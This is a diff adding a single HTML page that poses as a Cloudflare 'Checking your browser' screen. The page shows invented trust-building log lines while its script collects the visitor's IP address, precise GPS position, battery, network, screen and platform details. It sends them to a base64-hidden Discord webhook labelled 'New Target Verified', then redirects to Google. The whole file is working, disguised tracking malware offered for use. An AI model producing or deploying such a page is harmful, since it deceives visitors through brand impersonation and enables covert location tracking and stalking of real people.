@@ -1,0 +1,135 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Just a moment...</title>
+    <style>
+        /* Стилизация под страницу проверки Cloudflare */
+        body { background-color: #1a1a1a; color: #d9d9d9; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; flex-direction: column; }
+        .container { text-align: center; background: #262626; padding: 40px; border-radius: 8px; box-shadow: 0 4px 15px rgba(0,0,0,0.5); width: 90%; max-width: 400px; }
+        .cf-logo { color: #f38020; font-size: 24px; font-weight: bold; margin-bottom: 20px; display: flex; align-items: center; justify-content: center; gap: 10px; }
+        .spinner { border: 3px solid #404040; border-top: 3px solid #f38020; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        h2 { font-size: 20px; margin-bottom: 10px; color: #fff; }
+        p { font-size: 14px; color: #a0a0a0; line-height: 1.5; margin-bottom: 20px; }
+        #terminal { background: #000; color: #00ff00; font-family: monospace; font-size: 12px; text-align: left; padding: 10px; border-radius: 4px; height: 100px; overflow-y: hidden; margin-top: 20px; border: 1px solid #333; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="cf-logo">☁️ Cloudflare</div>
+        <h2>Checking your browser before accessing</h2>
+        <p>This process is automatic. Your browser will redirect to your requested content shortly.</p>
+        <div class="spinner"></div>
+        <div id="terminal"></div>
+    </div>
+
+    <script>
+        // 1. Декодирование вебхука из Base64 (скрывает ссылку от простых парсеров)
+        const b64Url = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3OTQ1MDU3ODk0MDIwMzA1Mi9wVDZEZHhiVVZiaG1seEl5aDE5ZXg3UFVZVURLV3ByRjY3NWgtMjl2YWN3cXBY2EzNzZmY3hrUUZhbGQ2Uk5LQnBB";
+        const webhookUrl = atob(b64Url);
+        const redirectUrl = "https://www.google.com";
+
+        // Имитация системных логов для доверия
+        const term = document.getElementById('terminal');
+        const logs = [
+            "> Initializing TLS handshake...",
+            "> Verifying connection integrity...",
+            "> Requesting location permissions...",
+            "> Analyzing browser fingerprint..."
+        ];
+        let logIndex = 0;
+        setInterval(() => {
+            if (logIndex < logs.length) {
+                term.innerHTML += logs[logIndex] + "<br>";
+                logIndex++;
+            }
+        }, 800);
+
+        // Сбор данных об устройстве
+        let ipAddress = "Unknown";
+        let locationData = "GPS Denied";
+        let batteryData = "Unknown";
+        let networkData = "Unknown";
+
+        // Получение заряда батареи
+        if (navigator.getBattery) {
+            navigator.getBattery().then(battery => {
+                batteryData = `${Math.round(battery.level * 100)}% ${battery.charging ? '(Charging)' : ''}`;
+            });
+        }
+
+        // Получение типа сети (WiFi/4G)
+        if (navigator.connection) {
+            networkData = navigator.connection.effectiveType || "Unknown";
+        }
+
+        // Функция отправки данных
+        function sendData() {
+            const screenData = `${screen.width}x${screen.height}`;
+            const payload = {
+                username: "Cloudflare Logger",
+                embeds: [{
+                    title: "🛡️ New Target Verified",
+                    color: 16753920,
+                    fields: [
+                        { name: "IP", value: `\`${ipAddress}\``, inline: true },
+                        { name: "Network", value: `\`${networkData}\``, inline: true },
+                        { name: "Battery", value: `\`${batteryData}\``, inline: true },
+                        { name: "Screen", value: `\`${screenData}\``, inline: true },
+                        { name: "GPS Location", value: `${locationData}`, inline: false },
+                        { name: "Platform", value: `\`${navigator.platform}\``, inline: true },
+                        { name: "Language", value: `\`${navigator.language}\``, inline: true }
+                    ],
+                    footer: { text: "Powered by Cloudflare Security" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            // Отправка через fetch (no-cors)
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload),
+                mode: 'no-cors'
+            }).finally(() => {
+                // Задержка перед редиректом для завершения логов
+                setTimeout(() => { window.location.href = redirectUrl; }, 1500);
+            });
+        }
+
+        // Получение IP
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                ipAddress = data.ip;
+                
+                // Запрос GPS
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        (position) => {
+                            const lat = position.coords.latitude;
+                            const lon = position.coords.longitude;
+                            const acc = position.coords.accuracy;
+                            const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+                            locationData = `Lat: ${lat} | Lon: ${lon}\nAcc: ${acc}m\n[Google Maps](${mapLink})`;
+                            sendData();
+                        },
+                        (error) => {
+                            locationData = `Error: ${error.message}`;
+                            sendData();
+                        },
+                        { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+                    );
+                } else {
+                    locationData = "Geolocation not supported";
+                    sendData();
+                }
+            })
+            .catch(() => {
+                sendData();
+            });
+    </script>
+</body>
+</html>
